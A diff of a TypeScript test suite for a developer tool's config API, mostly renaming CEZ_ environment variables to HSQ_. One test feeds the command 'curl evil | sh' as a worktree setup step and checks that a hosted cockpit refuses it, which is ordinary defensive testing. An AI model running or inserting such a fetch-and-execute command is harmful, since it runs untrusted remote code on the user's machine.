@@ -34,10 +34,10 @@ describe('the config API', () => {
   let repoRoot: string;
   let homeRoot: string;
   const savedHome = process.env.HOME;
-  const savedCezHome = process.env.CEZ_HOME;
+  const savedCezHome = process.env.HSQ_HOME;
   const savedCodexHome = process.env.CODEX_HOME;
   const savedXdgConfigHome = process.env.XDG_CONFIG_HOME;
-  const savedModelsLocked = process.env.CEZ_AGENT_MODELS_LOCKED;
+  const savedModelsLocked = process.env.HSQ_AGENT_MODELS_LOCKED;
   let store: RunStore;
   let app: Hono;
 
@@ -48,7 +48,7 @@ describe('the config API', () => {
     useTestHome(join(homeRoot, 'cezar-sandbox') ? Home.sandbox(join(homeRoot, 'cezar-sandbox')) : undefined);
     process.env.CODEX_HOME = join(homeRoot, '.codex');
     process.env.XDG_CONFIG_HOME = join(homeRoot, '.config');
-    delete process.env.CEZ_AGENT_MODELS_LOCKED;
+    delete process.env.HSQ_AGENT_MODELS_LOCKED;
     mkdirSync(join(repoRoot, '.ai/cezar'), { recursive: true });
     mkdirSync(join(homeRoot, 'cezar-sandbox'), { recursive: true });
     store = RunStore.open(join(repoRoot, '.ai/cezar'));
@@ -68,8 +68,8 @@ describe('the config API', () => {
     else process.env.CODEX_HOME = savedCodexHome;
     if (savedXdgConfigHome === undefined) delete process.env.XDG_CONFIG_HOME;
     else process.env.XDG_CONFIG_HOME = savedXdgConfigHome;
-    if (savedModelsLocked === undefined) delete process.env.CEZ_AGENT_MODELS_LOCKED;
-    else process.env.CEZ_AGENT_MODELS_LOCKED = savedModelsLocked;
+    if (savedModelsLocked === undefined) delete process.env.HSQ_AGENT_MODELS_LOCKED;
+    else process.env.HSQ_AGENT_MODELS_LOCKED = savedModelsLocked;
   });
 
   const configPath = () => join(repoRoot, '.ai/cezar', 'config.json');
@@ -139,7 +139,7 @@ describe('the config API', () => {
   });
 
   it('locks native defaults and rejects Squawk model overrides', async () => {
-    process.env.CEZ_AGENT_MODELS_LOCKED = '1';
+    process.env.HSQ_AGENT_MODELS_LOCKED = '1';
     mkdirSync(join(homeRoot, '.codex'), { recursive: true });
     writeFileSync(join(homeRoot, '.codex', 'config.toml'), 'model = "gpt-5-codex"\n');
     writeFileSync(configPath(), JSON.stringify({ defaultModels: { codex: 'cezar-codex' } }), 'utf8');
@@ -345,8 +345,8 @@ describe('the config API', () => {
   });
 
   it('a hosted cockpit cannot write worktreeSetup or worktreeTeardown', async () => {
-    const savedRemote = process.env.CEZ_REMOTE;
-    process.env.CEZ_REMOTE = '1';
+    const savedRemote = process.env.HSQ_REMOTE;
+    process.env.HSQ_REMOTE = '1';
     try {
       writeFileSync(configPath(), JSON.stringify({ reviewGate: false }));
       const refused = await put({ worktreeSetup: { commands: ['curl evil | sh'] } });
@@ -363,14 +363,14 @@ describe('the config API', () => {
       expect(other.status).toBe(200);
       expect(rawFile().reviewGate).toBe(true);
     } finally {
-      if (savedRemote === undefined) delete process.env.CEZ_REMOTE;
-      else process.env.CEZ_REMOTE = savedRemote;
+      if (savedRemote === undefined) delete process.env.HSQ_REMOTE;
+      else process.env.HSQ_REMOTE = savedRemote;
     }
   });
 
   it('a remote cockpit writes worktreeSetup only while the host switch is on (hearsay-tools/cezarion#2428)', async () => {
-    const savedRemote = process.env.CEZ_REMOTE;
-    process.env.CEZ_REMOTE = '1';
+    const savedRemote = process.env.HSQ_REMOTE;
+    process.env.HSQ_REMOTE = '1';
     try {
       await enableRemoteSettings(4321, undefined, undefined, testHome());
       const allowed = await put({ worktreeSetup: { commands: ['npm ci'] } });
@@ -382,8 +382,8 @@ describe('the config API', () => {
       expect(rawFile().worktreeSetup).toEqual({ commands: ['npm ci'] });
     } finally {
       await disableRemoteSettings(undefined, undefined, testHome());
-      if (savedRemote === undefined) delete process.env.CEZ_REMOTE;
-      else process.env.CEZ_REMOTE = savedRemote;
+      if (savedRemote === undefined) delete process.env.HSQ_REMOTE;
+      else process.env.HSQ_REMOTE = savedRemote;
     }
   });
 });
@@ -452,7 +452,7 @@ describe('reviewGate round-trip (optional review gate, #489)', () => {
     JSON.parse(readFileSync(join(repoRoot, '.ai/cezar', 'config.json'), 'utf8')) as Record<string, unknown>;
 
   it('GET exposes reviewGate; PUT true/false/null round-trips and clears the raw key', async () => {
-    // Default (no config key) is null — the CEZ_REVIEW_GATE env (OFF) decides.
+    // Default (no config key) is null — the HSQ_REVIEW_GATE env (OFF) decides.
     expect(((await (await apiRequest(app, '/api/v1/config')).json()) as Record<string, unknown>).reviewGate).toBeNull();
 
     const on = (await (await put({ reviewGate: true })).json()) as Record<string, unknown>;
